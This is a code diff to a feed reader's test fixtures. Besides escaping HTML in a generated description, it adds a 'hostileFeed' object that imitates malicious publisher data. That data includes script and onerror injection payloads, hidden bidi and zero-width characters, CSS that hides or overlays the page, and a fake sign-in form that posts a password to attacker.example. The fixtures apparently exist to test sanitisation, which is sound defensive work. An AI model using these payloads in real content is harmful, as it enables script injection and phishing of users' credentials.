@@ -160,9 +160,26 @@ export function createFeedDescription(): string {
   return Array.from(
     { length: 40 },
     (_, index) =>
-      `Part ${index + 1}: observations & ideas for <curious> readers.`
+      `Part ${index + 1}: observations &amp; ideas for &lt;curious&gt; readers.`
   ).join(" ");
 }
+
+/** Feed data as a hostile publisher, or a hand-edited file, could supply it. */
+export const hostileFeed = {
+  feedTitle:
+    "Notes on &lt;canvas&gt;\u202E<script>window.stolen = true</script>\u200B",
+  feedDescription:
+    'All about &lt;canvas&gt;<img src="x" onerror="window.stolen = true">\u2066',
+  articleTitle:
+    'Drawing with &lt;canvas&gt;\u202E<img src="x" onerror="window.stolen = true">',
+  author: "Jane\u202E Doe\u200B",
+  summary: [
+    '<p style="position:fixed;inset:0" class="xaga-reader-title">Learn <b>sha\u200Bpes</b></p>',
+    "<style>header{display:none}</style>",
+    '<form action="https://attacker.example"><input name="password"><button>Sign in</button></form>',
+    "<script>window.stolen = true</script>",
+  ].join(""),
+};
 
 /** A full related-results list with wrapped titles, as in a populated library. */
 export function createReaderOverflowFixtures(): Article[] {
